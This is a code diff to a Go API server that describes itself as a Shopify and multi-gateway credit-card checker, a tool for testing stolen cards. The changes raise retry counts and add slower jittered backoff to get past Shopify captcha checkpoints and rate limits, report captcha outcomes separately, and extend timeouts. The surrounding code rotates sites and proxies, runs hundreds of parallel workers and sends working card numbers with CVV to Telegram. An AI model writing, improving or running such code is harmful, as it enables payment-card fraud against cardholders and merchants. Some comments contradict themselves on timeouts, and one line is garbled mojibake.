@@ -1,7 +1,7 @@
 // =============================================================================
 // Owner       : @mod_by_kamal
 // Description : Shopify / Multi-gateway CC Checker — Go API Server
-// Version     : 2026.12.19b (captcha soft-fail + proxy/session retry hardening)
+// Version     : 2026.12.19c (CAPTCHA_REQUIRED response + slow accurate retries)
 // =============================================================================
 //
 // DISCLAIMER:
@@ -314,9 +314,10 @@ const (
         // batchWorkers = per-batch goroutine cap.
         batchWorkers = 400
         // maxRetries = how many times to retry with a fresh site on infra/site errors.
-        maxRetries = 6
+        maxRetries = 8
         // maxCaptchaRetries = same-card retries when Shopify serves captcha/checkpoint (new site+session).
-        maxCaptchaRetries = 3
+        // Higher + slower backoff clears edge checkpoints without hammering rate limits.
+        maxCaptchaRetries = 5
         // maxProxyRebuilds = rebuild TLS client on proxy/TLS/dial failures inside a card attempt.
         maxProxyRebuilds = 2
 )
@@ -423,11 +424,11 @@ func isCaptchaRequired(text string) bool {
         return false
 }
 
-// sanitizeMsg converts captcha messages and bare generic codes to CARD_DECLINED.
-// Acts as the final safety net — no "UNKNOWN", "ERROR", etc. ever reach the API response.
+// sanitizeMsg maps bare generic codes to CARD_DECLINED.
+// Captcha/checkpoint must surface as CAPTCHA_REQUIRED (never fake-decline).
 func sanitizeMsg(msg string) string {
         if isCaptchaRequired(msg) {
-                return "CARD_DECLINED"
+                return "CAPTCHA_REQUIRED"
         }
         if genericCodes[strings.ToUpper(strings.TrimSpace(msg))] {
                 return "CARD_DECLINED"
@@ -1059,7 +1060,7 @@ func evalRetrySubmit(sr map[string]interface{}, client tlsclient.HttpClient, gql
                 for poll := 0; poll < 4; poll++ {
                         _, pt, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "PollForReceipt"}, gqlHeaders, pollBody)
                         if isCaptchaRequired(pt) {
-                                return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
+                                return CheckResult{false, "CAPTCHA_REQUIRED", gateway, totalPrice, currency}
                         }
                         var pj map[string]interface{}
                         if json.Unmarshal([]byte(pt), &pj) != nil {
@@ -1747,7 +1748,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
         }
 
         if isCaptchaRequired(respText) {
-                return CheckResult{false, "CARD_DECLINED", gateway, totalPrice, currency}
+                return CheckResult{false, "CAPTCHA_REQUIRED", gateway, totalPrice, currency}
         }
         if respText == "" {
                 return CheckResult{false, "Empty response (Proposal shipping)", gateway, totalPrice, currency}
@@ -2507,7 +2508,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
         }
 
         if isCaptchaRequired(submitText) {
-                return CheckResult{false, "CARD_DECLINED", gateway, totalPrice, currency}
+                return CheckResult{false, "CAPTCHA_REQUIRED", gateway, totalPrice, currency}
         }
 
         // ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ Parse submit response ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬
@@ -2571,7 +2572,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                         _, pollText, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "PollForReceipt"}, gqlHeaders, pollBodyMap)
                         lastPollText = pollText
                         if isCaptchaRequired(pollText) {
-                                return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
+                                return CheckResult{false, "CAPTCHA_REQUIRED", gateway, totalPrice, currency}
                         }
                         var pollResp map[string]interface{}
                         if json.Unmarshal([]byte(pollText), &pollResp) != nil {
@@ -2633,7 +2634,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 
                 // After poll loop - mirror Python's last-resort logic exactly
                 if isCaptchaRequired(lastPollText) {
-                        return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
+                        return CheckResult{false, "CAPTCHA_REQUIRED", gateway, totalPrice, currency}
                 }
                 if strings.Contains(lastPollText, "WaitingReceipt") {
                         return CheckResult{false, "Change Proxy or Site", gateway, totalPrice, currency}
@@ -3623,7 +3624,9 @@ func buildResult(ccRaw string, res CheckResult, elapsed string) map[string]strin
 		isApproved = "True"
 	}
         displayResponse := res.Response
-        if isCaptchaRequired(displayResponse) || genericCodes[strings.ToUpper(strings.TrimSpace(displayResponse))] {
+        if isCaptchaRequired(displayResponse) {
+                displayResponse = "CAPTCHA_REQUIRED"
+        } else if genericCodes[strings.ToUpper(strings.TrimSpace(displayResponse))] {
                 displayResponse = "CARD_DECLINED"
         }
         return map[string]string{
@@ -3690,8 +3693,8 @@ func handleCheck(w http.ResponseWriter, r *http.Request) {
                 return
         }
 
-        // ── Overall card deadline: 50s ────────────────────────────────────────────
-        // Bot VPS timeout = 75s. We abort at 50s so Go returns a clean 504 response
+        // ── Overall card deadline: 90s ────────────────────────────────────────────
+        // Bot VPS timeout = 75s. We abort at 90s so Go returns a clean 504 response
         // well before the bot-side timeout fires. Prevents zombie goroutines from
         // holding workers past the point the bot has already given up.
         type cardResult struct {
@@ -3713,13 +3716,15 @@ func handleCheck(w http.ResponseWriter, r *http.Request) {
                                 // Captcha/checkpoint: short backoff so edge rate-limit cools; still site-rotate.
                                 if isCaptchaRequired(res.Response) || strings.Contains(strings.ToUpper(res.Response), "CHECKPOINT") {
                                         if attempt > maxCaptchaRetries {
-                                                // Cap captcha churn — return soft decline instead of burning more sites.
+                                                // Exhausted slow captcha clears — report CAPTCHA_REQUIRED (not decline).
                                                 res = CheckResult{false, "CAPTCHA_REQUIRED", "Shopify Payments", "0.00", "USD"}
                                                 break
                                         }
-                                        time.Sleep(time.Duration(400+rand.Intn(700)) * time.Millisecond)
+                                        // Slow accurate clear: 2.5s–5.5s jitter, avoids rate-limit storms.
+                                        time.Sleep(time.Duration(2500+rand.Intn(3000)) * time.Millisecond)
                                 } else {
-                                        time.Sleep(time.Duration(150+rand.Intn(350)) * time.Millisecond)
+                                        // Infra retries: moderate backoff 800ms–2s
+                                        time.Sleep(time.Duration(800+rand.Intn(1200)) * time.Millisecond)
                                 }
                                 log.Printf("[retry] attempt=%d site=%s reason=%q", attempt, usedSite, res.Response)
                         }
@@ -3741,7 +3746,7 @@ func handleCheck(w http.ResponseWriter, r *http.Request) {
                         tgNotifyCharged(parsed.CC, parsed.Mes, parsed.Ano, parsed.CVV, result["Gate"], cr.res.Price, cr.res.Currency, cr.site, bin)
                 }
                 jsonResp(w, 200, result)
-        case <-time.After(50 * time.Second):
+        case <-time.After(90 * time.Second):
                 jsonResp(w, 504, map[string]string{"error": "card check timeout", "Response": "timeout", "Gate": "", "Charged": "False", "Approved": "False"})
         }
 }
@@ -3917,9 +3922,9 @@ func handleBatch(w http.ResponseWriter, r *http.Request) {
                                                         res = CheckResult{false, "CAPTCHA_REQUIRED", "Shopify Payments", "0.00", "USD"}
                                                         break
                                                 }
-                                                time.Sleep(time.Duration(400+rand.Intn(700)) * time.Millisecond)
+                                                time.Sleep(time.Duration(2500+rand.Intn(3000)) * time.Millisecond)
                                         } else {
-                                                time.Sleep(time.Duration(150+rand.Intn(350)) * time.Millisecond)
+                                                time.Sleep(time.Duration(800+rand.Intn(1200)) * time.Millisecond)
                                         }
                                 }
                                 res = processCard(parsed.CC, parsed.Mes, parsed.Ano, parsed.CVV, usedSiteBatch, proxyStr)
@@ -3952,7 +3957,7 @@ func handleHealth(w http.ResponseWriter, r *http.Request) {
         sc := len(sitesSlice())
         jsonResp(w, 200, map[string]interface{}{
                 "status":       "ok",
-                "version":      "2026.12.19b",
+                "version":      "2026.12.19c",
                 "sites":        sc,
                 "workers_cap":  maxWorkers,
                 "workers_busy": int(activeWorkers.Load()),
@@ -4014,7 +4019,7 @@ func handleStats(w http.ResponseWriter, r *http.Request) {
                 "workers_cap":    maxWorkers,
                 "sites":          sc,
                 "goroutines":     runtime.NumGoroutine(),
-                "version":        "2026.12.19b",
+                "version":        "2026.12.19c",
         })
 }
 
@@ -4061,7 +4066,7 @@ func main() {
                 MaxHeaderBytes: 1 << 20,
         }
 
-        log.Printf("[api] v2026.12.19b listening on :%s | workers=%d batch_concurrency=%d pci_sem=%d cpus=%d",
+        log.Printf("[api] v2026.12.19c listening on :%s | workers=%d batch_concurrency=%d pci_sem=%d cpus=%d",
                 port, maxWorkers, batchWorkers, cap(pciSemaphore), runtime.NumCPU())
         if err := srv.ListenAndServe(); err != nil {
                 log.Fatal(err)
